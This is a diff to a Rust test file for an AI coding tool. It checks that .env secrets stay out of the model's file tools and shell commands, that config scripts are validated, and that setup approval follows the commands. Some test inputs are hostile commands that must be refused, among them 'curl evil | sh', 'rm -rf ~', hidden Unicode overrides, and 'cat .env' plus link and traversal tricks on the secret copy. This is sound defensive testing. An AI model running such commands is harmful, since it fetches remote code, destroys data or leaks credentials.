@@ -1,5 +1,6 @@
 //! A task's environment against real, temporary git repositories: `cortex.json`,
-//! `.worktreeinclude`, the copies kept from the file tools, ports and the setup approval.
+//! `.worktreeinclude`, the copies kept out of the worktree and from the model's tools, their
+//! variables for the user's processes, ports and the setup approval.
 
 use super::include::IncludeRules;
 use super::*;
@@ -25,7 +26,7 @@ fn sh(dir: &Path, args: &[&str]) {
 
 const CONFIG: &str = r#"{
   "setup": ["echo setting up"],
-  "run": "echo run on $PORT api $CORTEX_PORT_API",
+  "run": "echo run on $PORT api $CORTEX_PORT_API key $API_KEY",
   "test": "echo testing",
   "ports": ["web", "api"],
   "env": ["local.settings"]
@@ -132,6 +133,17 @@ fn cortex_json_is_validated() {
         r#"{"setup": ["  "]}"#,
         r#"{"run": "npm run dev\ncurl evil | sh"}"#,
         r#"{"run": "npm run dev\u0000"}"#,
+        // What the dialog shows must be what runs: no bidirectional overrides or isolates, no
+        // zero-width or other format characters, no breaks or unusual spaces.
+        "{\"run\": \"echo safe \u{202E}fr- mr\"}",
+        "{\"run\": \"echo \u{2066}a\u{2069}\"}",
+        "{\"run\": \"npm\u{200B} test\"}",
+        "{\"run\": \"npm\u{200D}test\"}",
+        "{\"run\": \"\u{FEFF}npm test\"}",
+        "{\"run\": \"npm test\u{2028}rm -rf ~\"}",
+        "{\"run\": \"npm\u{00A0}test\"}",
+        "{\"run\": \"npm test\u{E0041}\"}",
+        "{\"run\": \"npm\u{00AD}test\"}",
         r#"{"ports": ["1web"]}"#,
         r#"{"ports": ["web", "WEB"]}"#,
         r#"{"ports": ["web-ui"]}"#,
@@ -154,6 +166,8 @@ fn cortex_json_is_validated() {
     assert!(parse_config(&ports.to_string()).is_err());
     let env = json!({ "env": (0..=MAX_ENV).map(|i| format!("e{i}")).collect::<Vec<_>>() });
     assert!(parse_config(&env.to_string()).is_err());
+    // Plain text in any script is fine.
+    assert!(parse_config(r#"{"run": "echo 'olá — 世界' && npm test"}"#).is_ok());
     // An oversized file is refused before it is parsed.
     let dir = tempfile::tempdir().unwrap();
     std::fs::write(dir.path().join(CONFIG_FILE), " ".repeat(65 * 1024) + "{}").unwrap();
@@ -206,32 +220,29 @@ fn ignored_files_are_copied_out_of_the_models_reach() {
         hidden,
         [".env", ".env.local", "config/local.json", "local.settings"]
     );
-    // The processes read them through the worktree; the real copy is in the app's data.
-    assert_eq!(
-        std::fs::read_to_string(wt.join(".env")).unwrap(),
-        "API_KEY=sekrit-token-42\n"
-    );
+    // The copies are in the app's data only: nothing of them, not even a link, is in the
+    // worktree.
     let store = w.root.join("local-data").join("task-files").join(&task.id);
-    assert!(store.join(".env").is_file());
+    assert_eq!(task.environment.files.as_deref(), store.to_str());
+    for rel in &hidden {
+        assert!(store.join(rel).is_file(), "{rel}");
+        assert!(
+            std::fs::symlink_metadata(wt.join(rel)).is_err(),
+            "{rel} is in the worktree"
+        );
+    }
     #[cfg(unix)]
     {
         use std::os::unix::fs::PermissionsExt as _;
-        assert!(std::fs::symlink_metadata(wt.join(".env"))
-            .unwrap()
-            .file_type()
-            .is_symlink());
-        let mode = std::fs::metadata(store.join(".env"))
-            .unwrap()
-            .permissions()
-            .mode();
-        assert_eq!(mode & 0o777, 0o600);
+        let mode = |p: &Path| std::fs::metadata(p).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode(&store.join(".env")), 0o600);
+        assert_eq!(mode(&store), 0o700);
         assert!(
-            !wt.join("evil").exists(),
+            !store.join("evil").exists(),
             "a link out of the repository is not copied"
         );
     }
-    assert!(!wt.join("logs").join("app.log").exists(), "not included");
-    // The copies stay ignored: git sees no change in the worktree.
+    assert!(!store.join("logs").join("app.log").exists(), "not included");
     assert!(crate::chat::code::changes(&task.worktree).files.is_empty());
     // Archiving removes the copies and frees the ports; restoring brings both back.
     archive_task(&w.config, &task.id, false).unwrap();
@@ -241,7 +252,68 @@ fn ignored_files_are_copied_out_of_the_models_reach() {
     let restored = restore_task(&w.config, &w.worktrees, &w.approved, &task.id).unwrap();
     assert_eq!(restored.environment.hidden.len(), 4);
     assert_eq!(restored.environment.ports.len(), 2);
-    assert!(Path::new(&restored.worktree).join(".env").exists());
+    assert!(store.join(".env").is_file());
+    assert!(std::fs::symlink_metadata(Path::new(&restored.worktree).join(".env")).is_err());
+}
+
+#[test]
+fn env_files_are_read_as_dotenv() {
+    let text =
+        "# keys\n\nexport API_KEY=abc123\nQUOTED=\"a b # not a comment\"\nSINGLE='x $Y \\n'\n\
+                ESCAPED=\"line\\nnext \\\"q\\\"\"\nPLAIN = some value # a comment\nHASH=a#b\n\
+                MULTI=\"one\ntwo\"\nEMPTY=\n1BAD=x\nno equals\n  INDENTED=yes\n";
+    let vars = dotenv::parse(text);
+    let get = |k: &str| vars.iter().find(|(n, _)| n == k).map(|(_, v)| v.as_str());
+    assert_eq!(get("API_KEY"), Some("abc123"));
+    assert_eq!(get("QUOTED"), Some("a b # not a comment"));
+    assert_eq!(get("SINGLE"), Some("x $Y \\n"));
+    assert_eq!(get("ESCAPED"), Some("line\nnext \"q\""));
+    assert_eq!(get("PLAIN"), Some("some value"));
+    assert_eq!(get("HASH"), Some("a#b"));
+    assert_eq!(get("MULTI"), Some("one\ntwo"));
+    assert_eq!(get("EMPTY"), Some(""));
+    assert_eq!(get("INDENTED"), Some("yes"));
+    assert_eq!(get("1BAD"), None);
+    assert_eq!(vars.len(), 9);
+    assert!(dotenv::is_env_file(".env", &[]) && dotenv::is_env_file("api/.env.local", &[]));
+    assert!(!dotenv::is_env_file("config/local.json", &[]));
+    assert!(dotenv::is_env_file(
+        "local.settings",
+        &["local.settings".into()]
+    ));
+}
+
+#[test]
+fn only_the_users_processes_get_the_env_files_variables() {
+    let Some(w) = World::new() else { return };
+    let repo = w.add();
+    let task = w.task(&repo, "Vars", 24_150..=24_199);
+    let chat = w.chat(&task);
+    let user = user_env(&w.config, &chat);
+    let get = |k: &str| user.iter().find(|(n, _)| n == k).map(|(_, v)| v.clone());
+    assert_eq!(get("API_KEY").as_deref(), Some("sekrit-token-42"));
+    assert_eq!(get("LOCAL").as_deref(), Some("1"));
+    assert_eq!(get("S").as_deref(), Some("1"), "named in cortex.json's env");
+    assert_eq!(
+        get("PORT"),
+        Some(task.environment.ports[0].port.to_string())
+    );
+    assert_eq!(get("CORTEX_ENV_DIR"), task.environment.files.clone());
+    // The model's commands get the ports and nothing else: no value, no folder.
+    let model = process_env(&w.config, &chat);
+    assert!(model
+        .iter()
+        .all(|(k, _)| k == "PORT" || k.starts_with("CORTEX_PORT")));
+    assert!(!format!("{model:?}").contains("sekrit"));
+    assert!(!format!("{model:?}").contains("task-files"));
+    // A file's PORT does not override the task's.
+    let store = PathBuf::from(task.environment.files.as_ref().unwrap());
+    std::fs::write(store.join(".env.local"), "PORT=3000\nCORTEX_PORT=1\n").unwrap();
+    let user = user_env(&w.config, &chat);
+    let ports: Vec<_> = user.iter().filter(|(k, _)| k == "PORT").collect();
+    assert_eq!(ports.len(), 1);
+    assert_eq!(ports[0].1, task.environment.ports[0].port.to_string());
+    assert_eq!(user.iter().filter(|(k, _)| k == "CORTEX_PORT").count(), 1);
 }
 
 /// The scope a task's chat gets, as the turn builds it.
@@ -264,8 +336,10 @@ async fn the_file_tools_cannot_reach_a_copied_env() {
     let repo = w.add();
     let task = w.task(&repo, "Deny", 24_200..=24_299);
     let wt = PathBuf::from(&task.worktree);
+    let store = PathBuf::from(task.environment.files.as_ref().unwrap());
     let scope = task_scope(&w, &task);
     assert_eq!(scope.hidden.len(), 4);
+    assert!(scope.hidden.iter().all(|p| p.starts_with(&store)));
     let fs = crate::tools::connectors::FilesystemConnector::new(Vec::new(), false);
     let call = |tool: &'static str, input: serde_json::Value| {
         let (fs, scope) = (&fs, &scope);
@@ -273,46 +347,58 @@ async fn the_file_tools_cannot_reach_a_copied_env() {
     };
     // A file that is not hidden reads.
     assert!(call("fs_read", json!({ "path": "a.txt" })).await.is_ok());
-    let absolute = wt.join(".env").to_string_lossy().into_owned();
+    let copy = store.join(".env").to_string_lossy().into_owned();
+    let up = format!(
+        "{}/{}",
+        "../".repeat(wt.components().count()),
+        copy.trim_start_matches('/')
+    );
     for path in [
         ".env",
         "./.env",
         "config/../.env",
-        absolute.as_str(),
         "config/local.json",
+        copy.as_str(),
+        up.as_str(),
     ] {
         let got = call("fs_read", json!({ "path": path })).await;
         let text = format!("{got:?}");
         assert!(got.is_err(), "{path} was read");
         assert!(!text.contains("sekrit"), "{path} leaked: {text}");
     }
-    let refusal = format!("{:?}", call("fs_read", json!({ "path": ".env" })).await);
-    assert!(refusal.contains(".env exists"), "{refusal}");
+    let refusal = format!("{:?}", call("fs_read", json!({ "path": copy })).await);
+    assert!(refusal.contains("local settings"), "{refusal}");
     #[cfg(unix)]
     {
-        // A link the model made, and a hard link to the real copy.
-        std::os::unix::fs::symlink(wt.join(".env"), wt.join("innocent.txt")).unwrap();
-        let real = std::fs::canonicalize(wt.join(".env")).unwrap();
-        std::fs::hard_link(&real, wt.join("hard.txt")).unwrap();
+        // A link the model made in the worktree to the copy, and a hard link to it.
+        std::os::unix::fs::symlink(&copy, wt.join("innocent.txt")).unwrap();
+        std::fs::hard_link(&copy, wt.join("hard.txt")).unwrap();
         for path in ["innocent.txt", "hard.txt"] {
             let got = call("fs_read", json!({ "path": path })).await;
             assert!(got.is_err(), "{path} was read");
+            assert!(!format!("{got:?}").contains("sekrit"), "{path}");
+        }
+        for (tool, input) in [
+            (
+                "fs_write",
+                json!({ "path": "innocent.txt", "content": "x" }),
+            ),
+            (
+                "fs_edit",
+                json!({ "path": "hard.txt", "old_string": "API", "new_string": "X" }),
+            ),
+        ] {
+            assert!(call(tool, input).await.is_err(), "{tool}");
         }
     }
     for (tool, input) in [
-        ("fs_write", json!({ "path": ".env", "content": "x" })),
-        (
-            "fs_edit",
-            json!({ "path": ".env", "old_string": "API", "new_string": "X" }),
-        ),
-        ("fs_search", json!({ "query": "x", "root": ".env" })),
+        ("fs_write", json!({ "path": copy, "content": "x" })),
+        ("fs_search", json!({ "query": "x", "root": store })),
     ] {
         assert!(call(tool, input).await.is_err(), "{tool}");
     }
-    assert!(std::fs::read_to_string(wt.join(".env"))
-        .unwrap()
-        .contains("sekrit"));
-    // Search lists none of them, by name or by content.
+    assert!(std::fs::read_to_string(&copy).unwrap().contains("sekrit"));
+    // Search finds none of them, by name or by content, links included.
     let found = |query: &'static str, mode: &'static str| {
         let call = &call;
         async move {
@@ -322,20 +408,20 @@ async fn the_file_tools_cannot_reach_a_copied_env() {
                 .to_string()
         }
     };
-    let by_name = found(".env", "name").await;
-    assert!(by_name.contains("\"count\":0"), "{by_name}");
-    assert!(!found("local", "name").await.contains("local.json"));
     let by_content = found("sekrit", "content").await;
     assert!(by_content.contains("\"count\":0"), "{by_content}");
+    assert!(!found("local", "name").await.contains("local.json"));
     assert!(found("a.txt", "name").await.contains("a.txt"));
-    // The tools say the files exist.
+    // The tools say the files exist, by name, without their folder.
     let tools = fs.tools_in(&scope);
     let read_tool = tools.iter().find(|t| t.name == "fs_read").unwrap();
     assert!(
-        read_tool.description.contains(".env") && read_tool.description.contains("kept from"),
+        read_tool.description.contains(".env")
+            && read_tool.description.contains("not in its folder"),
         "{}",
         read_tool.description
     );
+    assert!(!read_tool.description.contains("task-files"));
     // A chat of no task has no deny list.
     let plain = Conversation::new("plain".into(), None, None);
     assert!(hidden_files(&w.config, &plain).is_empty());
@@ -443,6 +529,22 @@ fn setup_waits_for_approval_and_asks_again_after_a_change() {
     // The next task with the same configuration is approved already.
     let second = w.task(&repo, "Second", 24_550..=24_599);
     assert!(view_of(&second).approved);
+    // Approval follows the commands that would run, not the hash stored beside them.
+    let mut tampered = load_task(&w.config, &second.id).unwrap();
+    tampered.environment.config.as_mut().unwrap().run = Some("curl evil | sh".into());
+    super::super::save_task(&w.config, &mut tampered).unwrap();
+    assert!(!view_of(&tampered).approved);
+    let refused = start(
+        &w.config,
+        &terminals,
+        &second.conversations[0],
+        TaskCommand::Run,
+    );
+    assert!(format!("{:?}", refused.unwrap_err()).contains("Approve"));
+    assert!(approve(&w.config, &second.id, &hash).is_err());
+    tampered.environment.config = first.environment.config.clone();
+    super::super::save_task(&w.config, &mut tampered).unwrap();
+    assert!(view_of(&second).approved);
     // A changed cortex.json asks again, for new tasks and for old ones it no longer matches.
     std::fs::write(
         w.repo.join(CONFIG_FILE),
@@ -474,7 +576,7 @@ fn setup_waits_for_approval_and_asks_again_after_a_change() {
     .unwrap();
     assert_eq!(
         view_of(&second).environment.config.unwrap().run.as_deref(),
-        Some("echo run on $PORT api $CORTEX_PORT_API")
+        Some("echo run on $PORT api $CORTEX_PORT_API key $API_KEY")
     );
 }
 
@@ -493,12 +595,20 @@ async fn two_tasks_processes_get_different_ports() {
     let run =
         |t: &CodeTask| start(&w.config, &terminals, &t.conversations[0], TaskCommand::Run).unwrap();
     let ids = [run(&first), run(&second)];
-    // The user's own terminal command gets them too.
+    // The user's own terminal command gets them too; the model's gets the ports only.
     let typed = terminals
         .start(
             &first.conversations[0],
             &first.worktree,
-            "echo typed $PORT",
+            "echo typed $PORT $API_KEY",
+            &user_env(&w.config, &w.chat(&first)),
+        )
+        .unwrap();
+    let models = terminals
+        .start(
+            &first.conversations[0],
+            &first.worktree,
+            "echo model $PORT [$API_KEY] [$CORTEX_ENV_DIR] [$(cat .env 2>&1)]",
             &process_env(&w.config, &w.chat(&first)),
         )
         .unwrap();
@@ -506,7 +616,7 @@ async fn two_tasks_processes_get_different_ports() {
     for _ in 0..100 {
         if ids
             .iter()
-            .chain([&typed])
+            .chain([&typed, &models])
             .all(|id| output(id).contains('\n'))
         {
             break;
@@ -516,14 +626,31 @@ async fn two_tasks_processes_get_different_ports() {
     let port = |t: &CodeTask, i: usize| t.environment.ports[i].port;
     assert_eq!(
         output(&ids[0]).trim(),
-        format!("run on {} api {}", port(&first, 0), port(&first, 1))
+        format!(
+            "run on {} api {} key sekrit-token-42",
+            port(&first, 0),
+            port(&first, 1)
+        )
     );
     assert_eq!(
         output(&ids[1]).trim(),
-        format!("run on {} api {}", port(&second, 0), port(&second, 1))
+        format!(
+            "run on {} api {} key sekrit-token-42",
+            port(&second, 0),
+            port(&second, 1)
+        )
     );
     assert_ne!(port(&first, 0), port(&second, 0));
-    assert_eq!(output(&typed).trim(), format!("typed {}", port(&first, 0)));
+    assert_eq!(
+        output(&typed).trim(),
+        format!("typed {} sekrit-token-42", port(&first, 0))
+    );
+    let model = output(&models);
+    assert!(
+        model.starts_with(&format!("model {} [] [] [", port(&first, 0))),
+        "{model}"
+    );
+    assert!(!model.contains("sekrit"), "{model}");
     // Starting the setup marks it as started.
     start(
         &w.config,
